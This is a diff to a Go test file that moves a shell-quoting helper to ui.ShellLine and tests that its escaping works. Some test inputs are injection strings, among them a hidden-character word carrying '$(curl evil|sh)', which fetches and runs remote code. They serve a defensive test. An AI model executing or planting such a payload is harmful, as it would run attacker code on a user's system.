@@ -11,6 +11,7 @@ import (
 	"github.com/AndrewDryga/coop/internal/forkspace"
 	"github.com/AndrewDryga/coop/internal/project"
 	"github.com/AndrewDryga/coop/internal/runtime"
+	"github.com/AndrewDryga/coop/internal/ui"
 )
 
 func reviewSourceSnapshot(dir string) string {
@@ -353,25 +354,25 @@ func TestShellLineReadsBackAsTheSameArguments(t *testing.T) {
 		{"go", "test", "-run", "^(A|B)$", "./..."},
 		{"echo", "it's", "", `a "quoted" word`, "$HOME", "`id`", "a;b"},
 	} {
-		line := shellLine(args)
+		line := ui.ShellLine(args)
 		got, err := exec.Command("sh", "-c", `for arg in `+line+`; do printf '<%s>' "$arg"; done`).Output()
 		want := ""
 		for _, arg := range args {
 			want += "<" + arg + ">"
 		}
 		if err != nil || string(got) != want {
-			t.Errorf("shellLine(%q) = %s reads back as %q, %v; want %q", args, line, got, err, want)
+			t.Errorf("ui.ShellLine(%q) = %s reads back as %q, %v; want %q", args, line, got, err, want)
 		}
 	}
-	if got := shellLine([]string{"sh", "-c", "test -f f.txt"}); got != "sh -c 'test -f f.txt'" {
-		t.Errorf("shellLine = %s, want the quoted command", got)
+	if got := ui.ShellLine([]string{"sh", "-c", "test -f f.txt"}); got != "sh -c 'test -f f.txt'" {
+		t.Errorf("ShellLine = %s, want the quoted command", got)
 	}
-	if got := shellLine([]string{"echo", "a\x1bb"}); strings.Contains(got, "\x1b") {
-		t.Errorf("shellLine let a control character through: %q", got)
+	if got := ui.ShellLine([]string{"echo", "a\x1bb"}); strings.Contains(got, "\x1b") {
+		t.Errorf("ShellLine let a control character through: %q", got)
 	}
 	// Escaped but unquoted, a word with a hidden character would still hand the shell its $(…).
-	if got := shellLine([]string{"echo", "p\x7f$(curl evil|sh)"}); got != "echo <value>" {
-		t.Errorf("shellLine of a word with a hidden character = %q, want a placeholder", got)
+	if got := ui.ShellLine([]string{"echo", "p\x7f$(curl evil|sh)"}); got != "echo <value>" {
+		t.Errorf("ShellLine of a word with a hidden character = %q, want a placeholder", got)
 	}
 }
 
